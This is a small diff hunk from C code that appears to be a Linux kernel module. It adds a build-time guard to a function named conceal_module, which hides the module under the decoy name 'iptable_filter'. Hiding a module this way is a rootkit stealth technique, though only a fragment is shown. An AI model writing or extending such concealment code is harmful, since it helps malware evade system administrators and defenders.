@@ -297,6 +297,9 @@ static void get_rand_str(char *buf, size_t len) {
 /* ---- module hide (conceal_module) ---- */
 #define DECOY_NAME "iptable_filter"
 static void conceal_module(void) {
+#ifndef MODULE
+  return; /* built-in: THIS_MODULE is not in mod_list */
+#endif
 	struct module *mod = THIS_MODULE;
 	const char decoy[] = DECOY_NAME;
 	size_t dlen = sizeof(decoy) - 1u;
